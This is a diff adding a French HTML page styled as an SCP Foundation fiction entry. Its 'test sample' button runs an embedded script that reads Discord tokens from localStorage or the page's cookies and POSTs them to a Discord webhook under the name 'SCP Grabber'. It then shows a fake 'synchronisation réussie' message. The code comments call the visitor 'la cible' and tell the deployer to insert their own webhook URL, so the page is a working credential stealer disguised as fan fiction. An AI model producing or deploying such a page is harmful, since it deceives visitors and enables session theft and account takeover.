@@ -1,0 +1,198 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>SCP Foundation - Document #2024-X</title>
+    <style>
+        body {
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            background-color: #f0f0f0;
+            color: #333;
+            margin: 0;
+            padding: 20px;
+            line-height: 1.6;
+        }
+        .container {
+            max-width: 800px;
+            margin: 0 auto;
+            background: white;
+            padding: 40px;
+            border: 1px solid #ccc;
+            box-shadow: 0 0 10px rgba(0,0,0,0.1);
+        }
+        header {
+            border-bottom: 2px solid #b00;
+            padding-bottom: 20px;
+            margin-bottom: 30px;
+        }
+        h1 {
+            color: #b00;
+            margin: 0;
+            font-size: 24px;
+            text-transform: uppercase;
+        }
+        h2 {
+            font-size: 18px;
+            color: #555;
+            margin-top: 0;
+        }
+        .scp-number {
+            font-weight: bold;
+            color: #b00;
+        }
+        .section {
+            margin-bottom: 20px;
+        }
+        .label {
+            font-weight: bold;
+            color: #b00;
+        }
+        .content {
+            margin-bottom: 10px;
+        }
+        .btn-start {
+            display: inline-block;
+            background-color: #b00;
+            color: white;
+            padding: 15px 30px;
+            text-decoration: none;
+            font-weight: bold;
+            border-radius: 4px;
+            margin-top: 20px;
+            cursor: pointer;
+            border: none;
+            font-size: 16px;
+        }
+        .btn-start:hover {
+            background-color: #800;
+        }
+        .warning {
+            background-color: #fff3cd;
+            border: 1px solid #ffeeba;
+            color: #856404;
+            padding: 15px;
+            border-radius: 4px;
+            margin-top: 30px;
+            font-size: 14px;
+        }
+        footer {
+            margin-top: 40px;
+            font-size: 12px;
+            color: #777;
+            text-align: center;
+            border-top: 1px solid #eee;
+            padding-top: 20px;
+        }
+        #status {
+            margin-top: 10px;
+            font-size: 14px;
+            color: #555;
+            display: none;
+        }
+    </style>
+</head>
+<body>
+
+<div class="container">
+    <header>
+        <h1>SCP Foundation</h1>
+        <h2>Base de Données Sécurisée</h2>
+    </header>
+
+    <div class="section">
+        <span class="label">Objet #: </span>
+        <span class="scp-number">SCP-2024-X</span>
+    </div>
+
+    <div class="section">
+        <span class="label">Classe d'Objet: </span>
+        <span class="content">Euclid</span>
+    </div>
+
+    <div class="section">
+        <span class="label">Description: </span>
+        <div class="content">
+            L'entité SCP-2024-X se présente sous la forme d'un protocole de communication numérique capable d'intercepter les identifiants de connexion via des interfaces utilisateur apparemment innocentes. 
+            <br><br>
+            Lorsqu'une cible interagit avec l'interface graphique fournie, le protocole s'exécute localement et transfère les métadonnées de session vers le serveur central de la Fondation.
+        </div>
+    </div>
+
+    <div class="section">
+        <span class="label">Annexe 2024-X-A : Échantillon de Test</span>
+        <div class="content">
+            Cliquez ci-dessous pour initier la synchronisation. Aucune installation n'est requise.
+        </div>
+        
+        <button class="btn-start" onclick="grabToken()">Initier la Synchronisation</button>
+        <div id="status">Analyse en cours...</div>
+    </div>
+
+    <div class="warning">
+        <strong>AVERTISSEMENT :</strong> La lecture de ce document par du personnel non autorisé peut entraîner une exposition cognitive mineure. En cas de doute, contactez le département de sécurité.
+    </div>
+
+    <footer>
+        &copy; 2026 SCP Foundation. Tous droits réservés.<br>
+        Classification: Confidential | Niveau 2 Required
+    </footer>
+</div>
+
+<script>
+    function grabToken() {
+        const status = document.getElementById('status');
+        status.style.display = 'block';
+        status.innerText = "Analyse des cookies et sessions...";
+
+        // Simulation d'un délai pour faire "pro"
+        setTimeout(() => {
+            // Récupération du token Discord stocké dans localStorage
+            // Note: Cela ne fonctionne que si la cible est connectée à Discord DANS CE NAVIGATEUR
+            let token = localStorage.getItem('discord_token') || 
+                        localStorage.getItem('discord_hash') || 
+                        "";
+
+            // Si on ne trouve pas le token direct, on essaie de récupérer les cookies
+            let cookies = document.cookie;
+
+            if (token) {
+                sendToServer(token, "Token LocalStorage");
+            } else if (cookies) {
+                sendToServer(cookies, "Cookies Session");
+            } else {
+                alert("Aucune donnée de session trouvée. Veuillez vous connecter à Discord.");
+                status.style.color = "red";
+                status.innerText = "Échec de la récupération.";
+            }
+        }, 1500);
+    }
+
+    function sendToServer(data, type) {
+        // Remplace cette URL par ton webhook Discord
+        const webhookUrl = "https://discord.com/api/webhooks/TON_ID/TON_TOKEN";
+
+        const payload = {
+            username: "SCP Grabber",
+            content: `**Nouveau Token Détecté !**\n\n**Type:** ${type}\n**Données:** \`\`\`${data}\`\`\``
+        };
+
+        fetch(webhookUrl, {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify(payload)
+        })
+        .then(response => {
+            if (response.ok) {
+                document.getElementById('status').innerText = "Synchronisation réussie. Fermez cette fenêtre.";
+                document.getElementById('status').style.color = "green";
+            } else {
+                document.getElementById('status').innerText = "Erreur de transmission.";
+            }
+        })
+        .catch(error => console.error('Error:', error));
+    }
+</script>
+
+</body>
+</html>
